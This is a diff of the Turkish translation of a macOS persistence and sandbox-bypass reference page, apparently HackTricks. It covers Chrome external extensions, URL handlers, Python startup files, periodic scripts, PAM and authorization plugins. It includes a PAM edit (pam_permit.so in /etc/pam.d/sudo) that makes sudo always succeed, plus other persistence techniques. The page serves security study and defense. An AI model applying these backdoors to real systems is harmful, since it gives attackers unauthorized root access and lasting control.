-Bunlar iki farklı yükleme yöntemidir. Chrome'un [external-install belgeleri](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions), *External Extensions* dosyası üzerinden sunulan bir extension'ı **Windows ve macOS kullanıcılarının onaylayıp etkinleştirmesi gerektiğini** belirtir; yalnızca bu JSON dosyası yazıldığı için çalıştırılmaz. macOS'ta tüm kullanıcılar için yükleme yapılırken Chrome, external-extension dosyasının ayrıcalıksız kullanıcılar tarafından değiştirilmesine karşı korunmasını da gerektirir. Managed `ExtensionInstallForcelist` veya `ExtensionSettings` policy'si, kullanıcı etkileşimi olmadan bir extension yükleyip sabitleyebilir; [Google'ın Mac policy kılavuzu](https://support.google.com/chrome/a/answer/7517624), managed configuration'ı açıklar ve force-installed extension'ların kullanıcı tarafından kaldırılamayacağını belirtir. Bu, policy dağıtım yöntemidir; kullanıcı başına çalışan bir `defaults write` kısayolu değildir.<sup>[[49]](#references)</sup>
+Bunlar iki farklı yükleme yöntemidir. Chrome'un [harici yükleme belgeleri](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions), **Windows ve macOS kullanıcılarının onaylayıp etkinleştirmesi gerektiğini** bir *Harici Uzantılar* dosyası aracılığıyla sunulan bir uzantı; sırf bu JSON dosyası yazıldı diye çalıştırılmaz. macOS'te tüm kullanıcılar için yükleme yapılırken Chrome, harici uzantı dosyasının ayrıcalıksız kullanıcılar tarafından değiştirilmesine karşı da korunmasını şart koşar. Yönetilen bir `ExtensionInstallForcelist` veya `ExtensionSettings` ilkesi, kullanıcı etkileşimi olmadan uzantıyı yükleyip sabitleyebilir; [Google'ın Mac ilke kılavuzu](https://support.google.com/chrome/a/answer/7517624) yönetilen yapılandırmayı açıklar ve zorunlu yüklenen uzantıların kullanıcı tarafından kaldırılamayacağını belirtir. Bu, ilke dağıtım yöntemidir; kullanıcı başına kullanılan bir `defaults write` kısayolu değildir.<sup>[[49]](#references)</sup>
 
 > [!WARNING]
-> macOS'ta *External Extensions* JSON manifest'i yerel bir CRX yerine **Chrome Web Store** update URL'sine işaret etmelidir. Managed policy dağıtımının kendine özgü enterprise ön koşulları vardır ve managed, kendi barındırdığı bir update URL'sine izin verebilir. Test profilinde yerel, unpacked bir extension kullanmak için Chrome'un developer-mode `--load-extension=/path` switch'i ayrı bir mekanizmadır ve bir External Extensions JSON dosyasını kendi kendini çalıştırır hâle getirmez. `Secure Preferences` dosyasına yazmayı, belgelenmiş kayıt yöntemlerinden herhangi biriyle eşdeğer kabul etmeyin.
+> macOS'te *Harici Uzantılar* JSON bildirimi, yerel bir CRX'i değil, bir **Chrome Web Mağazası** güncelleme URL'sini belirtmelidir. Yönetilen ilke dağıtımının kendine özgü kurumsal ön koşulları vardır ve yönetilen, kendi barındırdığı bir güncelleme URL'sine izin verebilir. Test profiline yerel, paketlenmemiş bir uzantı yüklemek için Chrome'un geliştirici modu `--load-extension=/path` anahtarı ayrı bir mekanizmadır; Harici Uzantılar JSON dosyasını kendi kendine çalışır hâle getirmez. `Secure Preferences` dosyasına yazmayı, belgelenmiş kayıt yöntemlerinden herhangi biriyle eşdeğer saymayın.
 
 ```bash
 # In a disposable browser account, propose a Chrome Web Store extension for enablement
@@ -1873,39 +1873,39 @@ cat > "$external_dir/$ext_id.json" <<'JSON'
 JSON
 ```
 
-Bu disposable account'ta Chrome'u başlatın ve enable prompt'u gözlemleyin; kullanıcı kabul ettiğinde extension'ın kendi davranışı execution PoC'si olur. Testten sonra manifest'i kaldırın ve bu profile'daki extension'ı devre dışı bırakın ya da kaldırın. Bu yol, araştırma Mac'indeki etkin Chrome profile'ında test edilmedi. Managed-policy yolu da orada uygulanmadı.
+Chrome'u bu geçici hesapta başlatıp etkinleştirme istemini gözlemleyin; kullanıcı onay verdikten sonra uzantının kendi davranışı, çalıştırma kavram kanıtını oluşturur. Testten sonra bildirimi kaldırın ve bu profilde uzantıyı devre dışı bırakın/kaldırın. Bu yöntem, araştırma Mac'indeki etkin Chrome profilinde **test edilmemiştir** . Yönetilen ilke yöntemi de orada devreye alınmamıştır.
 
-Force-install ve External Extensions, **Chrome Web Store** extension ID'lerini kullanır; HMAC imzalı `Secure Preferences` dosyasını düzenleyerek yerel bir extension'ı sessizce enjekte etme gibi daha düşük seviyeli yöntemler ve diğer Chromium-process abuse için bkz.:
+Zorunlu yükleme ve Harici Uzantılar başvurularında **Chrome Web Mağazası** uzantı kimlikleri kullanılır; profilin HMAC imzalı `Secure Preferences` dosyasını düzenleyerek yerel bir uzantıyı gizlice ekleme gibi daha alt düzey hileler ve diğer Chromium süreci kötüye kullanımları için şuraya bakın:
 
 {{#ref}}
 macos-security-and-privilege-escalation/macos-proces-abuse/macos-chromium-injection.md
 {{#endref}}
 
-### URL Scheme ve File-Type Handler'ları (LaunchServices)
+### <span class="translation-source-anchor" id="url-scheme--file-type-handlers-launchservices"></span>URL Şeması ve Dosya Türü İşleyicileri (LaunchServices)
 
-Yazı: [Custom URL Schemes Üzerinden Remote Mac Exploitation (Objective-See)](https://objective-see.org/blog/blog_0x38.html)<sup>[[52]](#references)</sup>
+Yazı: [Özel URL Şemalarıyla Uzaktan Mac İstismarı (Objective-See)](https://objective-see.org/blog/blog_0x38.html)<sup>[[52]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Tetikleyici, kurbanın bir bağlantıya (ör. Chrome/Brave/Safari'de) tıklaması veya kayıtlı türde bir dosyayı açmasıdır
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sandbox'ı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Tetikleyici, kurbanın bir bağlantıya tıklaması (ör. Chrome/Brave/Safari'de) veya kayıtlı türdeki bir dosyayı açmasıdır
+- TCC'yi aşma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-29"></span>Konum
 
-- **`CFBundleURLTypes`/`CFBundleURLSchemes`** (custom URL scheme) veya **`CFBundleDocumentTypes`** (dosya uzantısı/UTI) tanımlayan bir app bundle'ın `Info.plist` dosyası
-- Kullanıcı başına geçerli varsayılanlar **`~/Library/Preferences/com.apple.LaunchServices/com.apple.launchservices.secure.plist`** (`LSHandlers` dizisi) içinde görünebilir. URL scheme varsayılanı seçmek için Apple'ın desteklediği API `LSSetDefaultHandlerForURLScheme`'dir; bu plist dosyasına doğrudan yazmak, belgelenmiş bir kayıt veya cache güncelleme yöntemi değildir.
+- Bir uygulama paketinin `Info.plist` dosyasında **`CFBundleURLTypes`/`CFBundleURLSchemes`** (özel URL şeması) veya **`CFBundleDocumentTypes`** (dosya uzantısı/UTI) tanımlaması
+- Kullanıcı bazında geçerli varsayılanlar **`~/Library/Preferences/com.apple.LaunchServices/com.apple.launchservices.secure.plist`** içinde görünebilir (`LSHandlers` dizisi). URL şeması için varsayılanı seçmeye yönelik Apple tarafından desteklenen API `LSSetDefaultHandlerForURLScheme`'dir; bu plist dosyasına doğrudan yazmak, belgelenmiş bir kayıt veya önbellek güncelleme yöntemi değildir.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-21"></span>Açıklama ve İstismar
 
-Launch Services, URL scheme ve document ilişkilendirmelerini kayıtlı bir app'in `Info.plist` dosyasından alır. [Apple'ın kayıt kılavuzu](https://developer.apple.com/library/archive/documentation/Carbon/Conceptual/LaunchServicesConcepts/LSCTasks/LSCTasks.html), kaydın Finder app'i keşfettiğinde, boot veya login sırasında ya da açık bir kayıt API'si aracılığıyla gerçekleşebileceğini belirtir; bir app'i herhangi bir yere yazmak, kaydı hemen tetikleyeceğini garanti etmez. Kayıt tamamlandıktan sonra eşleşen bir URL veya document açılması, kullanıcının varsayılan handler seçimine ve normal macOS başlatma kontrollerine tabi olarak seçilen handler app'i başlatabilir. Desteklenen `LSSetDefaultHandlerForURLScheme` API'si, kullanıcının tercih ettiği URL handler'ını değiştirir; yeni bırakılan bir app'in otomatik olarak çalışmasını sağlamaz.<sup>[[52]](#references)</sup>
+Launch Services, URL şeması ve belge bildirimlerini kayıtlı bir uygulamanın `Info.plist` dosyasından alır. [Apple'ın kayıt kılavuzu](https://developer.apple.com/library/archive/documentation/Carbon/Conceptual/LaunchServicesConcepts/LSCTasks/LSCTasks.html), kayıt işleminin Finder uygulamayı keşfettiğinde gerçekleşebileceğini belirtir; ayrıca açılışta veya oturum açıldığında ya da açık bir kayıt API'si aracılığıyla gerçekleşebilir; bir uygulamayı yalnızca bir yere yazmak, işlemin hemen tetikleneceğini garanti etmez. Kayıt işleminden sonra eşleşen bir URL veya belgeyi açmak, kullanıcının varsayılan işleyici seçimine ve macOS'un olağan başlatma denetimlerine tabi olarak seçili işleyici uygulamasını başlatabilir. Desteklenen `LSSetDefaultHandlerForURLScheme` API'si kullanıcının tercih ettiği URL işleyicisini değiştirir; yeni bırakılmış bir uygulamanın otomatik olarak çalışmasını sağlamaz.<sup>[[52]](#references)</sup>
 
 ```bash
 # Inspect known handlers without registering an app or changing defaults
 /System/Library/Frameworks/CoreServices.framework/Frameworks/LaunchServices.framework/Support/lsregister -dump | grep -A3 "scheme:"
 ```
 
-macOS 26.5.2 araştırma Mac’inde hiçbir uygulama kaydedilmedi ve hiçbir handler tercihi değiştirilmedi. Gerçek bir handler’ı test etmek için, atılabilir bir kullanıcı hesabı kullanın; benzersiz bir scheme’e sahip, yalnızca işaretleyici içeren bir uygulama kaydedin, URL’sini çağırın, ardından uygulamayı ve kaydını kaldırın.
+macOS 26.5.2 araştırma Mac'inde hiçbir uygulama kaydedilmedi ve hiçbir işleyici tercihi değiştirilmedi. Gerçek bir işleyiciyi test etmek için geçici bir kullanıcı hesabı kullanın, benzersiz bir şemaya sahip yalnızca işaretleyici içeren bir uygulama kaydedin, URL'sini çağırın, ardından uygulamayı ve kaydını kaldırın.
 
-Dosya uzantısı ve URL-scheme handler’larını derinlemesine listeleme/abuse etme hakkında bilgi için bkz.:
+Dosya uzantısı ve URL şeması işleyicilerini ayrıntılı biçimde listeleme/istismar etme için bkz.:
 
 {{#ref}}
 macos-security-and-privilege-escalation/macos-file-extension-apps.md
@@ -1913,36 +1913,36 @@ macos-security-and-privilege-escalation/macos-file-extension-apps.md
 
 <a id="python-startup-files-pth--usercustomize--sitecustomize"></a>
 
-### Python başlangıç dosyaları (`.pth` / `.start` / `usercustomize` / `sitecustomize`)
+### <span class="translation-source-anchor" id="python-startup-files-pth--start--usercustomize--sitecustomize"></span>Python başlangıç dosyaları (`.pth` / `.start` / `usercustomize` / `sitecustomize`)
 
-Açıklama: [https://docs.python.org/3/library/site.html](https://docs.python.org/3/library/site.html)<sup>[[56]](#references)</sup>
+Yazı: [https://docs.python.org/3/library/site.html](https://docs.python.org/3/library/site.html)<sup>[[56]](#references)</sup>
 
-- Sandbox’u bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - İlgili Python interpreter’ı, söz konusu site dizini etkin durumdayken başlatıldığında çalışır; tetiklenme tüm virtual environment’larda, Python build’lerinde veya başlangıç bayraklarında aynı değildir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - Interpreter’ı başlatan süreç hangi ayrıcalıklara/TCC’ye sahipse onlarla çalışır
+- Sandbox'ı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - İlgili Python yorumlayıcısı, söz konusu site dizini etkin durumdayken başlatıldığında çalışır; tetikleyici sanal ortamlar, Python derlemeleri veya başlangıç bayrakları arasında evrensel değildir
+- TCC'yi aşma: [🔴](https://emojipedia.org/large-red-circle)
+  - Yorumlayıcıyı başlatan işlemin ayrıcalıkları/TCC'siyle çalışır
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-30"></span>Konum
 
-- **`$(python3 -m site --user-site)/*.pth`** (macOS framework build’leri: `~/Library/Python/<X.Y>/lib/python/site-packages/`)
-  - Root gerekmez (kullanıcı tarafından yazılabilir)
-  - **Tetikleyici**: Bu Python build’inin user site etkin durumdayken başlatılması; `site` modülü etkin site dizinlerindeki `.pth` dosyalarını işler
-- **`<site-packages>/*.start`** (Python 3.15+; kullanıcı veya interpreter site dizini)
-  - Bu dizini içeren ve `site` yükleyen bir interpreter’ın başlatılması.<sup>[[58]](#references)[[59]](#references)</sup>
+- **`$(python3 -m site --user-site)/*.pth`** (macOS çerçeve derlemeleri: `~/Library/Python/<X.Y>/lib/python/site-packages/`)
+  - Root erişimi gerekmez (kullanıcı tarafından yazılabilir)
+  - **Tetikleyici**: kullanıcı sitesi etkin olan bu Python derlemesinin başlatılması; `site` modülü, etkin site dizinlerindeki `.pth` dosyalarını işler
+- **`<site-packages>/*.start`** (Python 3.15+; kullanıcı veya yorumlayıcı site dizini)
+  - **Tetikleyici**: bu dizini içeren ve `site`.<sup>[[58]](#references)[[59]](#references)</sup> modülünü yükleyen bir yorumlayıcının başlatılması
 - **`<user-site>/usercustomize.py`**
-  - Root gerekmez
-  - **Tetikleyici**: User site etkin durumdayken başlatılması (`site` tarafından otomatik içe aktarılır)
+  - Root erişimi gerekmez
+  - **Tetikleyici**: kullanıcı sitesi etkin durumdayken başlatma (`site` tarafından otomatik içe aktarılır)
 - **`<prefix>/site-packages/sitecustomize.py`** (ör. `/opt/homebrew/lib/python3.13/site-packages/` veya sistem yolları)
-  - Interpreter’ın konumuna bağlı olarak root/admin gerekebilir
-  - **Tetikleyici**: Bu site dizinini içeren bir interpreter’ın başlatılması
+  - Yorumlayıcının konumuna bağlı olarak root/yönetici erişimi gerekebilir
+  - **Tetikleyici**: bu site dizinini içeren bir yorumlayıcının başlatılması
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-22"></span>Açıklama ve Sömürü
 
-Python, başlangıçta normalde `site` modülünü içe aktarır ve etkin `site-packages` dizinlerinde `.pth` dosyalarını tarar. Yollar eklemenin yanı sıra, `import ` ile başlayan bir `.pth` satırı, adı geçen modül başka bir yerde hiç kullanılmasa bile Python kodu çalıştırır. Python ayrıca `sitecustomize` modülünü ve **user site etkin olduğunda** `usercustomize` modülünü içe aktarmayı dener.<sup>[[56]](#references)</sup> Tetikleyici, değiştirilmiş dizini gören bir interpreter’ın daha sonra başlatılmasıdır. `-S`, `site` işlemesini devre dışı bırakır; `-s`, `-I` veya `PYTHONNOUSERSITE` **user-site** varyantlarını devre dışı bırakır. `-I` genel olarak global `sitecustomize` modülünü devre dışı bırakmaz. Virtual environment’lar da user site’ı dışarıda bırakabilir. Kullanılan belirli interpreter için `python3 -m site` komutunu kontrol edin.
+Başlangıçta Python normalde `site` modülünü içe aktarır ve etkin `site-packages` dizinlerini `.pth` dosyaları için tarar. Yol eklemenin yanı sıra, `.pth` dosyasındaki `import ` ile başlayan bir satır, adı geçen modül başka hiçbir yerde kullanılmasa bile Python kodunu çalıştırır. Python ayrıca `sitecustomize` modülünü ve, **kullanıcı sitesi etkin olduğunda**, `usercustomize` modülünü içe aktarmaya çalışır.<sup>[[56]](#references)</sup> Tetikleyici, değiştirilmiş dizini gören bir yorumlayıcının daha sonra başlatılmasıdır. `-S`, `site` işlemesini devre dışı bırakır; `-s`, `-I` veya `PYTHONNOUSERSITE`, **kullanıcı sitesi** varyantlarını devre dışı bırakır. `-I`, genel bir `sitecustomize` modülünü genellikle devre dışı bırakmaz. Sanal ortamlar kullanıcı sitesini de hariç tutabilir. Belirli yorumlayıcıyı denetlemek için `python3 -m site` komutunu kullanın.
 
-**Python 3.15 ve sonraki sürümlerde**, bir site dizini ayrıca `pkg.mod:callable` giriş noktası içeren `<name>.start` dosyası barındırabilir. `site` modülü bu modülü içe aktarır ve uygulama paketi hiç içe aktarmasa bile interpreter başlangıcında sıfır argümanlı fonksiyonu çağırır. Örneğin, `foo.submod:initialize` içeren bir `foo.start`, kullanıcı kodundan önce `foo.submod.initialize()` işlevini çağırır. Etkin bir site dizinine yazabilen bir paket veya aktör bu başlangıç yolunu kullanabilir; bu özellik macOS ile sınırlı değildir. `foo.start`, `foo.pth` ile birlikte bulunduğunda Python 3.15+ `.pth` içe aktarma satırlarını atlayıp `.start` girişini kullanır; eski interpreter’lar ise `.start` dosyasını yok sayar ve `.pth` satırını çalıştırmaya devam eder. Bir wheel’i farklı interpreter’larda test ederken bu sürüm farkı önemlidir.<sup>[[58]](#references)[[59]](#references)[[60]](#references)</sup>
+**Python 3.15 ve sonraki sürümlerde** bir site dizini, `pkg.mod:callable` giriş noktasını içeren `<name>.start` dosyasını da barındırabilir. site modülü, uygulama paketi hiç içe aktarmasa bile, yorumlayıcı başlatılırken bu modülü içe aktarır ve sıfır bağımsız değişken alan işlevi çağırır. Örneğin, `foo.start` dosyasındaki `foo.submod:initialize` girdisi, kullanıcı kodundan önce `foo.submod.initialize()` işlevini çağırır. Etkin bir site dizinine yazabilen bir paket veya aktör bu başlangıç yolunu kullanabilir; bu, macOS ile sınırlı değildir. `foo.start`, `foo.pth` ile birlikte bulunduğunda Python 3.15+, `.start` girdisini tercih ederek `.pth` içe aktarma satırlarını atlar; eski yorumlayıcılar ise `.start` dosyasını yok sayar ve `.pth` satırını yine çalıştırır. Tekerleği farklı yorumlayıcılarda test ederken bu sürüm farkı önemlidir.<sup>[[58]](#references)[[59]](#references)[[60]](#references)</sup>
 
-Aşağıdaki PoC macOS 26.5.2 üzerinde çalıştırıldı. Bu test için `PYTHONUSERBASE`, user site’ı geçici bir dizine taşır; gerçek user site üzerinde değişiklik yapılmaz:
+Aşağıdaki PoC, macOS 26.5.2'de çalıştırıldı. `PYTHONUSERBASE`, bu test için kullanıcı sitesini geçici bir dizine taşır; gerçek kullanıcı sitesinde değişiklik yapılmaz:
 
 ```python
 import os, pathlib, subprocess, tempfile
@@ -1967,25 +1967,25 @@ with tempfile.TemporaryDirectory(prefix='ht-python-site-') as root:
     print('pth:', pth_marker.exists(), 'usercustomize:', user_marker.exists())
 ```
 
-Both işaretleyici göründü. Bu testte `-s`, `-I` veya `-S` ile tekrarlamak, her iki **user-site** işaretleyicisinin de görünmesini engelledi. Global bir site dizinindeki `sitecustomize` test edilmedi.
+Her iki işaretleyici de göründü. Testte `-s`, `-I` veya `-S` ile tekrarlandığında, **kullanıcı sitesi** işaretleyicilerinin ikisinin de görünmesi engellendi. Genel bir site dizinindeki `sitecustomize` test edilmedi.
 
-## Root Sandbox Bypass
+## <span class="translation-source-anchor" id="root-sandbox-bypass"></span>Root Sandbox Atlatma
 
 > [!TIP]
-> Burada, **root** olarak bir dosyaya **yazarak** bir şeyi kolayca çalıştırmanıza olanak tanıyan ve/veya başka **alışılmadık koşullar** gerektiren **sandbox bypass** için kullanışlı başlangıç konumlarını bulabilirsiniz.
+> Burada, **root** olarak **bir dosyaya yazarak** kolayca bir şey çalıştırmanıza olanak tanıyan **sandbox atlatma** için kullanışlı başlangıç konumlarını ve/veya başka **tuhaf koşullar** gerektiren konumları bulabilirsiniz.
 
-### Periodic
+### <span class="translation-source-anchor" id="periodic"></span>Periyodik
 
 > [!CAUTION]
-> **Tarihsel mekanizma:** macOS 26.5.2 test makinesinde `/usr/sbin/periodic`, `/etc/defaults/periodic.conf`, `/etc/periodic` ve `com.apple.periodic-*` launch daemon'ları mevcut değildir. Mevcut bir sistemde `/etc/periodic` oluşturmanın içeriğini zamanlanmış olarak çalıştıracağını varsaymayın. Aşağıdaki örneği kullanmadan önce hedef sürümde hem komutun hem de etkin bir zamanlayıcının bulunduğunu doğrulayın.
+> **Tarihsel mekanizma:** macOS 26.5.2 test makinesinde `/usr/sbin/periodic`, `/etc/defaults/periodic.conf`, `/etc/periodic` ve `com.apple.periodic-*` launch daemon'ları mevcut değildir. Güncel bir sistemde `/etc/periodic` oluşturmanın içeriğini zamanlanmış olarak çalıştıracağını varsaymayın. Aşağıdaki örneği kullanmadan önce hedef sürümde hem komutun hem de etkin bir zamanlayıcının bulunduğunu kontrol edin.
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0019/](https://theevilbit.github.io/beyond/beyond_0019/)<sup>[[27]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0019/](https://theevilbit.github.io/beyond/beyond_0019/)<sup>[[27]](#references)</sup>
 
-- Sandbox bypass için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
+- Sandbox'ı atlatmak için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
   - Ancak root olmanız gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-31"></span>Konum
 
 - `/etc/periodic/daily`, `/etc/periodic/weekly`, `/etc/periodic/monthly`, `/usr/local/etc/periodic`
   - Root gerekir
@@ -1994,9 +1994,9 @@ Writeup: [https://theevilbit.github.io/beyond/beyond_0019/](https://theevilbit.g
   - Root gerekir
   - **Tetikleyici**: Zamanı geldiğinde
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-23"></span>Açıklama ve İstismar
 
-Eski sürümlerde periodic script'leri (**`/etc/periodic`**), `/System/Library/LaunchDaemons/com.apple.periodic*` içindeki **launch daemon**'ları tarafından zamanlanıyordu. macOS Big Sur 11.5'ten itibaren periodic runner, periodic dizinlerindeki script'leri **her dosyanın sahibi** olarak çalıştırdı ve böylece daha önce var olan bir ayrıcalık yükseltme yolu kapandı.<sup>[[27]](#references)</sup> Aşağıdaki komutlar ve dizin listelemeleri tarihsel çıktılardır; macOS 26.5.2 test sonucu değildir.
+Daha eski sürümlerde, periyodik betikler (**`/etc/periodic`**) `/System/Library/LaunchDaemons/com.apple.periodic*` konumundaki **launch daemon'ları** tarafından zamanlanıyordu. macOS Big Sur 11.5'ten itibaren periyodik çalıştırıcı, periyodik dizinlerdeki betikleri **her dosyanın sahibi** olarak çalıştırdı, önceki bir ayrıcalık yükseltme yolunu kapattı.<sup>[[27]](#references)</sup> Aşağıdaki komutlar ve dizin listeleri tarihsel çıktılardır; macOS 26.5.2 test sonucu değildir.
 
 ```bash
 # Launch daemons that will execute the periodic scripts
@@ -2029,7 +2029,7 @@ total 8
 -rwxr-xr-x  1 root  wheel  620 May 13 00:29 999.local
 ```
 
-**`/etc/defaults/periodic.conf`** içinde belirtilen ve çalıştırılacak başka periyodik betikler de vardır:
+**`/etc/defaults/periodic.conf`** içinde belirtildiği üzere çalıştırılacak başka periyodik betikler de vardır:
 
 ```bash
 grep "Local scripts" /etc/defaults/periodic.conf
@@ -2038,33 +2038,33 @@ weekly_local="/etc/weekly.local"			# Local scripts
 monthly_local="/etc/monthly.local"			# Local scripts
 ```
 
-`periodic` ve launch daemon'larının yüklü ve etkin olduğu eski sistemlerde, `/etc/daily.local`, `/etc/weekly.local` ve `/etc/monthly.local` ek yürütme yollarıydı. Zararsız, salt okunur bir kontrol:
+`periodic` ve ona ait launch daemon'larının kurulu ve etkin olduğu eski sistemlerde, `/etc/daily.local`, `/etc/weekly.local` ve `/etc/monthly.local` ek çalıştırma yollarıydı. Zararsız, salt okunur bir kontrol:
 
 ```bash
 test -x /usr/sbin/periodic && ls /System/Library/LaunchDaemons/com.apple.periodic-*.plist
 ```
 
 > [!WARNING]
-> Doğrudan periodic dizinlerindeki script’lere owner-based kuralı uygulanıyordu. Geçmişte kullanılan `999.local` wrapper’ı, aynı sahiplik denetimini uygulamadan `/etc/daily.local`, `/etc/weekly.local` veya `/etc/monthly.local` dosyalarını source ediyordu; scheduler root olarak çalıştığında bu yerel dosyalar da root olarak çalışıyordu. Bu ayrım ve Big Sur 11.5 değişikliği [original research](https://theevilbit.github.io/beyond/beyond_0019/) içinde belgelenmiştir. `periodic` mevcut değilse bu yollardan hiçbirinin etkin olduğu varsayılmamalıdır.
+> Sahiplik kuralı, doğrudan periyodik dizinlerde bulunan betikler için geçerliydi. Tarihsel `999.local` sarmalayıcısı, aynı sahiplik denetimini yapmadan `/etc/daily.local`, `/etc/weekly.local` veya `/etc/monthly.local` dosyalarını kaynak olarak çalıştırıyordu; zamanlayıcı root olarak çalıştığında bu yerel dosyalar da root olarak çalışıyordu. Bu ayrım ve Big Sur 11.5 değişikliği [orijinal araştırmada](https://theevilbit.github.io/beyond/beyond_0019/) belgelenmiştir. `periodic` bulunmadığında bu yollardan herhangi birinin etkin olduğu varsayılmamalıdır.
 
 ### PAM
 
-Writeup: [Linux Hacktricks PAM](../linux-hardening/software-information/pam-pluggable-authentication-modules.md)\
-Writeup: [https://theevilbit.github.io/beyond/beyond_0005/](https://theevilbit.github.io/beyond/beyond_0005/)<sup>[[28]](#references)</sup>
+Yazı: [Linux Hacktricks PAM](../linux-hardening/software-information/pam-pluggable-authentication-modules.md)\
+Yazı: [https://theevilbit.github.io/beyond/beyond_0005/](https://theevilbit.github.io/beyond/beyond_0005/)<sup>[[28]](#references)</sup>
 
-- sandbox bypass için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
+- Korumalı alanı aşmak için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
   - Ancak root olmanız gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- TCC'yi aşma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-32"></span>Konum
 
-- Her zaman root gerekir
+- Her zaman root yetkisi gerekir
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-24"></span>Açıklama ve İstismar
 
-PAM, macOS içinde kolayca çalıştırılmaktan ziyade **persistence** ve malware konularına odaklandığından, bu blog ayrıntılı bir açıklama sunmayacaktır; bu tekniği daha iyi anlamak için **writeup’ları okuyun**.<sup>[[28]](#references)</sup>
+PAM, macOS içinde kolayca kod çalıştırmaktan ziyade **kalıcılığa** ve kötü amaçlı yazılımlara odaklandığından, bu blog ayrıntılı bir açıklama sunmayacak; bu tekniği daha iyi anlamak için **yazıları okuyun**.<sup>[[28]](#references)</sup>
 
-PAM modüllerini şununla kontrol edin:
+PAM modüllerini şu komutla kontrol edin:
 
 ```bash
 ls -l /etc/pam.d
@@ -2076,7 +2076,7 @@ PAM'i kötüye kullanan bir kalıcılık/ayrıcalık yükseltme tekniği, /etc/p
 auth       sufficient     pam_permit.so
 ```
 
-Yani şöyle bir şeye **benzeyecek**:
+Böylece **şuna benzer** görünür:
 
 ```bash
 # sudo: auth account password session
@@ -2089,12 +2089,12 @@ password   required       pam_deny.so
 session    required       pam_permit.so
 ```
 
-Ve bu nedenle **`sudo` kullanma girişimleri başarılı olacaktır**.
+Dolayısıyla **`sudo` kullanma girişimleri başarılı olur**.
 
 > [!CAUTION]
-> Bu dizinin TCC tarafından korunduğunu unutmayın; bu nedenle kullanıcının erişim izni isteyen bir istem görmesi çok olasıdır.
+> Bu dizinin TCC tarafından korunduğunu, bu nedenle kullanıcının erişim izni isteyen bir istemle karşılaşma olasılığının yüksek olduğunu unutmayın.
 
-Bir diğer iyi örnek de `su`; burada PAM modüllerine parametre vermenin de mümkün olduğunu görebilirsiniz (bu dosyaya backdoor da ekleyebilirsiniz):
+Bir diğer güzel örnek su'dur; burada PAM modüllerine parametre vermenin de mümkün olduğunu görebilirsiniz (bu dosyanın arka kapısını da ekleyebilirsiniz):
 
 ```bash
 cat /etc/pam.d/su
@@ -2107,24 +2107,24 @@ password   required       pam_opendirectory.so
 session    required       pam_launchd.so
 ```
 
-### Yetkilendirme Eklentileri
+### <span class="translation-source-anchor" id="authorization-plugins"></span>Yetkilendirme Eklentileri
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0028/](https://theevilbit.github.io/beyond/beyond_0028/)<sup>[[29]](#references)</sup>\
-Writeup: [https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65](https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65)<sup>[[30]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0028/](https://theevilbit.github.io/beyond/beyond_0028/)<sup>[[29]](#references)</sup>\
+Yazı: [https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65](https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65)<sup>[[30]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
+- Korumalı alanı aşmak için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
   - Ancak root olmanız ve ek yapılandırmalar yapmanız gerekir
-- TCC bypass: ???
+- TCC'yi aşma: ???
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-33"></span>Konum
 
 - `/Library/Security/SecurityAgentPlugins/`
-  - Root gerekir
-  - Eklentiyi kullanacak şekilde authorization database'i yapılandırmanız da gerekir
+  - Root yetkisi gerekir
+  - Yetkilendirme veritabanının eklentiyi kullanacak şekilde yapılandırılması da gerekir
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-25"></span>Açıklama ve İstismar
 
-Persistence sağlamak için, kullanıcı oturum açtığında çalıştırılacak bir authorization plugin oluşturabilirsiniz. Bu eklentilerden birinin nasıl oluşturulacağı hakkında daha fazla bilgi için önceki writeup'lara bakın (ve dikkatli olun; iyi yazılmamış bir eklenti oturum açmanızı engelleyebilir ve Mac'inizi recovery mode'dan temizlemeniz gerekebilir).<sup>[[29]](#references)[[30]](#references)</sup>
